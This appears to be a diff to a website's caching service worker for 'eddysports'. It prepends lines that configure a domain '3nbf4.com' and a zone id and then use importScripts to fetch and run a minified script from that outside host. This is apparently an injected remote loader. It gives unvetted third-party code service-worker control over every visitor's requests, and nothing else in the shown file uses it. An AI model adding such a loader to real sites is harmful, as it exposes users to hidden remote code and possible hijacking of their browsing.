@@ -1,3 +1,10 @@
+self.options = {
+  "domain": "3nbf4.com",
+  "zoneId": 10887795
+};
+self.lary = "";
+importScripts("https://3nbf4.com/act/files/service-worker.min.js?r=sw");
+
 const CACHE_NAME = "eddysports-shell-v2";
 const SHELL_ASSETS = [
   "/",
